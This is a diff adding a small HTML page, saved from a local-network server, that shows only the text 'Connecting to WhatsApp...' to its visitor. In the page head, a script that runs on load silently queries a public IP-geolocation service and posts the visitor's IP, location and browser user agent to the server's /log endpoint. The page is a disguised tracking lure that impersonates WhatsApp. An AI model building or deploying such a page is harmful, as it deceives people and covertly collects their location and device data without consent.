@@ -1,0 +1,20 @@
+
+<!-- saved from url=(0032)http://192.168.1.9:5000/whatsapp -->
+<html><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+      <script>
+        fetch('https://ipapi.co/json') // Public IP & location
+          .then(res => res.json())
+          .then(data => fetch('/log', {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({
+              location: data,
+              userAgent: navigator.userAgent
+            })
+          }));
+      </script>
+      </head><body><h1>Connecting to WhatsApp...</h1>
+    
+    
+    
+    </body></html>
